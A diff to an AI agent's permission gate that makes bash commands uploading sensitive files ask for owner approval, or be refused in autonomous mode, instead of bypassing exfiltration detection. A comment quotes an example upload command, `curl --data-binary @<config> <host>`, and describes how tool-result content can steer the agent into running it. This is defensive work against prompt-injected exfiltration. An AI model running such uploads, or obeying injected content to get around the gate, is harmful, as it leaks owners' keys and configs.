@@ -1226,8 +1226,9 @@ class SecurityGate:
 
         ``origin``:
           ``"user"``    — request comes from a present human (Telegram, CLI,
-                          Web). Bash commands skip ExfiltrationDetector and
-                          network/install approve-patterns. Always-blocked
+                          Web). Bash commands skip the network/install
+                          approve-patterns; an ExfiltrationDetector match asks
+                          (refused in AUTONOMOUS) instead of being refused. Always-blocked
                           patterns and denied_commands STILL refuse; the
                           write_file workspace gate still applies, as an
                           approval prompt rather than a refusal.
@@ -1257,16 +1258,66 @@ class SecurityGate:
         # extent it assembled, or the reason it could not), never by its name.
         is_computer = computer_action is not None or bool(computer_unknown)
 
-        # Sprint 11: exfiltration check (system origin only — when the user
-        # is not in the loop, network+sensitive-file combos are still blocked.
-        # User-initiated bash bypasses exfil per the trust model: a present
-        # human is responsible for what they ask the agent to send.)
-        if not is_user and self._exfil and tool_name == "bash" and command:
+        # Exfiltration check: a network command that names a sensitive file (a key, a credentials file,
+        # Prometheus's own config). At system origin it is refused, as since Sprint 11. At user origin it used
+        # to be skipped ("a present human is responsible for what they ask the agent to send"), but an owner
+        # turn is not only the owner's words: after a tool result the model may be choosing the command for
+        # whoever wrote that result, and `curl --data-binary @<config> <host>` then ran with no prompt. So an
+        # owner turn now ASKS, every time, before a remembered grant can cover it, and refuses in AUTONOMOUS
+        # (the mode asks nothing, and this is not an approval tier it may waive). Approval rather than refusal
+        # in an owner turn because the detector's patterns also match legitimate owner work (an mTLS client
+        # key, copying a deploy key the owner asked to copy).
+        if self._exfil and tool_name == "bash" and command:
             exfil_match = self._exfil.check_command(command)
-            if exfil_match:
+            if exfil_match and (not is_user or self._mode == PermissionMode.AUTONOMOUS):
                 reason = f"Exfiltration blocked: {exfil_match.reason}"
                 self._audit_log(tool_name, AuditDecision.DENY, reason, command)
                 return PermissionDecision.deny(reason)
+            if exfil_match:
+                # The floor first: an always-blocked pattern or a denied_commands entry in the same line is refused,
+                # as it would be without the upload (appending an upload must never make a refused command askable).
+                floor = self._check_blocked_command(command)
+                if floor:
+                    self._audit_log(tool_name, AuditDecision.DENY, floor, command)
+                    return PermissionDecision.deny(floor)
+                from prometheus.permissions.audit import AuditLogger
+                from prometheus.permissions.exfiltration import (
+                    SENSITIVE_UPLOAD_PREFIX,
+                    came_from_content,
+                    destination_hosts,
+                    reroutes,
+                    unread_destination,
+                )
+
+                hosts = destination_hosts(command)
+                if not hosts:
+                    where = "not recognised from the command line"
+                elif len(hosts) == 1:
+                    where = hosts[0]
+                else:
+                    where = "several: " + ", ".join(hosts) + " (the command names more than one; read it)"
+                if unread_destination(command):
+                    where += ("; the command also gives curl or wget a destination that cannot be read as a host "
+                              "here, so read the command")
+                if reroutes(command):
+                    where += "; the command reroutes the connection (--resolve, --connect-to or a proxy), so the "
+                    where += "real address may differ"
+                # repr, as every other reason in the gate: a newline, an escape or a direction mark in the command
+                # cannot make a line of its own in the prompt. Secrets in the line are masked as in the argument view.
+                shown = AuditLogger.redact_for_consent(command)
+                reason = (f"{SENSITIVE_UPLOAD_PREFIX} ({exfil_match.reason}).\n"
+                          f"Command: {shown!r}\n"
+                          f"Destination: {where}")
+                if came_from_content(command, hosts):
+                    reason += ("\nWARNING: this request matches content the agent read (a tool result or a message "
+                               "that is not yours), not something you asked for. Approve only if you meant to send "
+                               "this file there.")
+                self._audit_log(tool_name, AuditDecision.CONFIRM_PENDING, reason, command)
+                # No command in the target: derive_grant then has no extent and mints nothing, so the prompt offers
+                # no lasting scope. A grant could never cover this check (it runs before grants), and offering
+                # /remember for it would be consent under a false description.
+                self._remember_approve_target(reason, file_path=None, command=None)
+                return PermissionDecision.approve(reason)
 
         # AUTONOMOUS mode: suppress the APPROVAL tiers — never the FLOOR.
         #
